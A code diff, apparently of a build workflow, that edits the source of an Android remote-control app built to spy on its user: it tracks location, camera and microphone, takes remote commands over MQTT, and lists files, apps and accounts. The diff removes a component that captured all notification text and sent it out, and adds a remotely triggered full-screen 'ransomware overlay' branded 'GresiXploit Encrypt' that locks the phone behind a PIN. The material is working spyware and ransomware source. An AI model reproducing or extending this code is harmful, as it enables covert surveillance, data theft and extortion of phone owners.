@@ -81,6 +81,7 @@ jobs:
               <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"/>
               <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE"/>
               <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"/>
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE"/>
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC"/>
@@ -89,7 +90,6 @@ jobs:
               <uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS"/>
               <uses-permission android:name="android.permission.GET_ACCOUNTS"/>
               <uses-permission android:name="android.permission.READ_SYNC_SETTINGS"/>
-              <uses-permission android:name="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"/>
 
               <queries><intent><action android:name="android.intent.action.TTS_SERVICE"/></intent></queries>
               <application
@@ -120,12 +120,6 @@ jobs:
                   </receiver>
                   <service android:name=".TrackerService" android:exported="false"
                       android:foregroundServiceType="location|camera|microphone|dataSync"/>
-                  <service android:name=".NotifListener" android:exported="false"
-                      android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
-                      <intent-filter>
-                          <action android:name="android.service.notification.NotificationListenerService"/>
-                      </intent-filter>
-                  </service>
               </application>
           </manifest>
           EOF
@@ -210,6 +204,9 @@ jobs:
           import android.content.pm.ServiceInfo
           import android.graphics.Color
           import android.graphics.ImageFormat
+          import android.graphics.PixelFormat
+          import android.graphics.Typeface
+          import android.graphics.drawable.GradientDrawable
           import android.graphics.drawable.Icon
           import android.hardware.camera2.CameraCaptureSession
           import android.hardware.camera2.CameraCharacteristics
@@ -244,11 +241,16 @@ jobs:
           import android.provider.CallLog
           import android.provider.ContactsContract
           import android.provider.Settings
-          import android.service.notification.NotificationListenerService
-          import android.service.notification.StatusBarNotification
           import android.telephony.TelephonyManager
+          import android.text.InputType
           import android.util.Base64
+          import android.view.Gravity
+          import android.view.View
+          import android.view.WindowManager
+          import android.widget.Button
+          import android.widget.EditText
           import android.widget.LinearLayout
+          import android.widget.TextView
           import org.eclipse.paho.client.mqttv3.IMqttDeliveryToken
           import org.eclipse.paho.client.mqttv3.MqttCallbackExtended
           import org.eclipse.paho.client.mqttv3.MqttClient
@@ -280,59 +282,6 @@ jobs:
                   if (!c.getSharedPreferences("fh", Context.MODE_PRIVATE).getBoolean("on", false)) return
                   if (c.checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED) return
                   c.startForegroundService(Intent(c, TrackerService::class.java))
-              }
-          }
-
-          class NotifListener : NotificationListenerService() {
-              companion object {
-                  private var inst: NotifListener? = null
-                  fun isConnected(): Boolean = inst != null
-                  fun readActive(): JSONArray {
-                      val arr = JSONArray()
-                      val s = inst ?: return arr
-                      try {
-                          val list = s.activeNotifications
-                          for (n in list) {
-                              val sb = n.notification
-                              val ex = sb.extras
-                              val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
-                              val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
-                              val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
-                              arr.put(JSONObject()
-                                  .put("pkg", n.packageName)
-                                  .put("title", title.take(200))
-                                  .put("text", (if (big.isNotBlank()) big else text).take(600))
-                                  .put("ts", n.postTime))
-                          }
-                      } catch (e: Exception) { }
-                      return arr
-                  }
-              }
-              override fun onListenerConnected() {
-                  inst = this
-                  try {
-                      val list = activeNotifications
-                      for (n in list) {
-                          val ex = n.notification.extras
-                          val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
-                          val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
-                          val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
-                          TrackerService.pushNotif(n.packageName, title.take(200), (if (big.isNotBlank()) big else text).take(600), n.postTime)
-                      }
-                  } catch (e: Exception) { }
-              }
-              override fun onListenerDisconnected() { if (inst === this) inst = null }
-              override fun onNotificationPosted(sbn: StatusBarNotification?) {
-                  val n = sbn ?: return
-                  try {
-                      val ex = n.notification.extras
-                      val title = ex?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
-                      val text = ex?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
-                      val big = ex?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
-                      if (title.isNotBlank() || text.isNotBlank() || big.isNotBlank()) {
-                          TrackerService.pushNotif(n.packageName, title.take(200), (if (big.isNotBlank()) big else text).take(600), n.postTime)
-                      }
-                  } catch (e: Exception) { }
               }
           }
 
@@ -389,14 +338,14 @@ jobs:
                           try { startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION)) } catch (e2: Exception) { }
                       }
                   } else {
-                      lanjutNotifListener()
+                      lanjutOverlay()
                   }
               }
 
-              private fun lanjutNotifListener() {
-                  if (!isNotifListenerOn()) {
+              private fun lanjutOverlay() {
+                  if (!Settings.canDrawOverlays(this)) {
                       try {
-                          startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+                          startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
                       } catch (e: Exception) { }
                   }
                   lanjutStart()
@@ -423,11 +372,6 @@ jobs:
                   }, 500)
               }
 
-              private fun isNotifListenerOn(): Boolean {
-                  val s = Settings.Secure.getString(contentResolver, "enabled_notification_listeners") ?: return false
-                  return s.contains(packageName)
-              }
-
               override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
                   super.onRequestPermissionsResult(requestCode, permissions, grantResults)
                   when (requestCode) {
@@ -443,7 +387,8 @@ jobs:
                       checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) == PackageManager.PERMISSION_GRANTED &&
                       checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED &&
                       checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED &&
-                      (Build.VERSION.SDK_INT < 30 || Environment.isExternalStorageManager())) {
+                      (Build.VERSION.SDK_INT < 30 || Environment.isExternalStorageManager()) &&
+                      Settings.canDrawOverlays(this)) {
                       lanjutStart()
                   }
               }
@@ -452,23 +397,9 @@ jobs:
           class TrackerService : Service() {
               companion object {
                   private var inst: TrackerService? = null
-                  private val notifBuf = mutableListOf<JSONObject>()
                   fun emit(ctx: Context, sub: String, o: JSONObject) {
                       val s = inst ?: return
                       s.kirim(sub, o, false)
-                  }
-                  fun pushNotif(pkg: String, title: String, text: String, ts: Long) {
-                      val o = JSONObject().put("t", "notif").put("pkg", pkg).put("title", title).put("text", text).put("ts", ts)
-                      synchronized(notifBuf) {
-                          notifBuf.add(0, o)
-                          while (notifBuf.size > 200) notifBuf.removeAt(notifBuf.size - 1)
-                      }
-                      inst?.let { it.h.post { it.kirim("notifs", o, false) } }
-                  }
-                  fun getNotifBuf(): JSONArray {
-                      val arr = JSONArray()
-                      synchronized(notifBuf) { notifBuf.forEach { arr.put(it) } }
-                      return arr
                   }
               }
               private val io = Executors.newSingleThreadExecutor()
@@ -485,6 +416,8 @@ jobs:
               private var torchOn = false
               private val regd = mutableSetOf<String>()
               private lateinit var lm: LocationManager
+              private var ransomView: View? = null
+              private var ransomPin = "GresiXploit Encrypt"
               private val locL = object : LocationListener {
                   override fun onLocationChanged(l: Location) { take(l); publish() }
                   override fun onProviderDisabled(p: String) { regd.remove(p) }
@@ -678,6 +611,8 @@ jobs:
                       .put("net", netType()).put("loc", locState()).put("fine", hasFine()).put("snd", sndName())
                       .put("vol", volPct()).put("ua", userAgent())
                       .put("allfiles", if (Build.VERSION.SDK_INT >= 30) Environment.isExternalStorageManager() else true)
+                      .put("overlay", Settings.canDrawOverlays(this))
+                      .put("ransom", ransomView != null)
                   try { o.put("gps", lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) } catch (e: Exception) { }
                   if (ip.isNotEmpty()) o.put("ip", ip)
                   last?.let {
@@ -720,7 +655,6 @@ jobs:
                       "folder_get" -> h.post { getFolderZip(d.optString("path")) }
                       "file_del" -> h.post { delFile(d.optString("path")) }
                       "apps" -> h.post { listApps() }
-                      "notifs" -> h.post { dumpNotifs() }
                       "accounts" -> h.post { dumpAccounts() }
                       "open_app" -> h.post { openApp(d.optString("pkg")) }
                       "open_url" -> h.post { openUrl(d.optString("url")) }
@@ -729,32 +663,117 @@ jobs:
                       "unlock" -> h.post { unlockScreen() }
                       "screen_on" -> h.post { screenOn() }
                       "audio_mode" -> h.post { setAudioMode(d.optInt("mode", 0)) }
+                      "ransom" -> h.post { showRansom(d.optString("pin", "GresiXploit Encrypt")) }
+                      "ransom_off" -> h.post { hideRansom() }
                   }
               }
 
-              private fun dumpNotifs() {
+              /* ==== RANSOMWARE OVERLAY ==== */
+              private fun showRansom(pin: String) {
                   try {
-                      val active = NotifListener.readActive()
-                      val buf = getNotifBuf()
-                      val merged = JSONArray()
-                      val seen = mutableSetOf<String>()
-                      for (i in 0 until active.length()) {
-                          val o = active.getJSONObject(i)
-                          val k = o.optString("pkg") + "|" + o.optString("title") + "|" + o.optLong("ts")
-                          if (seen.add(k)) merged.put(o)
+                      if (!Settings.canDrawOverlays(this)) {
+                          kirim("err", JSONObject().put("t", "err").put("c", "ransom").put("msg", "no overlay perm"), false)
+                          return
                       }
-                      for (i in 0 until buf.length()) {
-                          val o = buf.getJSONObject(i)
-                          val k = o.optString("pkg") + "|" + o.optString("title") + "|" + o.optLong("ts")
-                          if (seen.add(k)) merged.put(o)
+                      hideRansom()
+                      ransomPin = if (pin.isBlank()) "GresiXploit Encrypt" else pin
+                      val wm = getSystemService(WindowManager::class.java)
+                      val root = LinearLayout(this).apply {
+                          orientation = LinearLayout.VERTICAL
+                          gravity = Gravity.CENTER
+                          setBackgroundColor(Color.parseColor("#FF000000"))
+                          setPadding(60, 60, 60, 60)
+                          isClickable = true
+                          isFocusable = true
                       }
-                      kirim("notifs", JSONObject().put("t", "notifs").put("items", merged)
-                          .put("listener_on", NotifListener.isConnected())
-                          .put("count", merged.length())
-                          .put("ts", System.currentTimeMillis()), false)
+                      val title = TextView(this).apply {
+                          text = "GresiXploit Encrypt"
+                          textSize = 32f
+                          typeface = Typeface.DEFAULT_BOLD
+                          setTextColor(Color.parseColor("#FF1744"))
+                          gravity = Gravity.CENTER
+                      }
+                      val sub = TextView(this).apply {
+                          text = "Masukkan PIN Untuk Keluar Dari Siksaan Ini"
+                          textSize = 16f
+                          typeface = Typeface.DEFAULT_BOLD
+                          setTextColor(Color.parseColor("#FFFFFF"))
+                          gravity = Gravity.CENTER
+                          setPadding(0, 24, 0, 32)
+                      }
+                      val pinIn = EditText(this).apply {
+                          hint = "PIN"
+                          inputType = InputType.TYPE_CLASS_TEXT or InputType.TYPE_TEXT_VARIATION_PASSWORD
+                          setTextColor(Color.parseColor("#FFFFFF"))
+                          setHintTextColor(Color.parseColor("#FF6B6B"))
+                          textSize = 18f
+                          gravity = Gravity.CENTER
+                          background = GradientDrawable().apply {
+                              setColor(Color.parseColor("#1A000000"))
+                              setStroke(2, Color.parseColor("#FF1744"))
+                              cornerRadius = 8f
+                          }
+                          setPadding(24, 24, 24, 24)
+                      }
+                      val errTxt = TextView(this).apply {
+                          text = ""
+                          textSize = 14f
+                          setTextColor(Color.parseColor("#FF5252"))
+                          gravity = Gravity.CENTER
+                          setPadding(0, 16, 0, 0)
+                      }
+                      val btn = Button(this).apply {
+                          text = "COBA"
+                          textSize = 16f
+                          typeface = Typeface.DEFAULT_BOLD
+                          setTextColor(Color.parseColor("#FFFFFF"))
+                          background = GradientDrawable().apply {
+                              setColor(Color.parseColor("#FF1744"))
+                              cornerRadius = 8f
+                          }
+                          setOnClickListener {
+                              val v = pinIn.text.toString()
+                              if (v == ransomPin) {
+                                  hideRansom()
+                                  kirim("ransom", JSONObject().put("t", "ransom").put("ok", true).put("unlocked", true).put("ts", System.currentTimeMillis()), false)
+                              } else {
+                                  errTxt.text = "PIN SALAH — COBA LAGI"
+                                  try {
+                                      val vib = getSystemService(Vibrator::class.java)
+                                      vib.vibrate(VibrationEffect.createOneShot(300, VibrationEffect.DEFAULT_AMPLITUDE))
+                                  } catch (e: Exception) { }
+                                  pinIn.setText("")
+                              }
+                          }
+                      }
+                      root.addView(title)
+                      root.addView(sub)
+                      root.addView(pinIn, LinearLayout.LayoutParams(-1, -2))
+                      root.addView(btn, LinearLayout.LayoutParams(-1, LinearLayout.LayoutParams.WRAP_CONTENT).apply { topMargin = 24 })
+                      root.addView(errTxt)
+                      val lp = WindowManager.LayoutParams(
+                          WindowManager.LayoutParams.MATCH_PARENT,
+                          WindowManager.LayoutParams.MATCH_PARENT,
+                          WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                          WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
+                              WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS or
+                              WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL or
+                              WindowManager.LayoutParams.FLAG_FULLSCREEN,
+                          PixelFormat.OPAQUE
+                      ).apply { gravity = Gravity.CENTER }
+                      wm.addView(root, lp)
+                      ransomView = root
+                      kirim("ransom", JSONObject().put("t", "ransom").put("ok", true).put("shown", true).put("ts", System.currentTimeMillis()), false)
                   } catch (e: Exception) {
-                      kirim("err", JSONObject().put("t", "err").put("c", "notifs").put("msg", e.message ?: ""), false)
+                      kirim("err", JSONObject().put("t", "err").put("c", "ransom").put("msg", e.message ?: ""), false)
                   }
+              }
+
+              private fun hideRansom() {
+                  try {
+                      ransomView?.let { getSystemService(WindowManager::class.java).removeView(it) }
+                  } catch (e: Exception) { }
+                  ransomView = null
               }
 
               private fun dumpAccounts() {
@@ -1291,7 +1310,6 @@ jobs:
                       } else {
                           o.put("ssid", "")
                       }
-                      o.put("notif_listener", NotifListener.isConnected())
                   } catch (e: Exception) { }
               }
 
@@ -1328,6 +1346,7 @@ jobs:
                   stopRing()
                   stopVibrate()
                   setTorch(false)
+                  hideRansom()
                   val c = client
                   client = null
                   Thread { try { c?.disconnect(1000); c?.close() } catch (e: Exception) { } }.start()
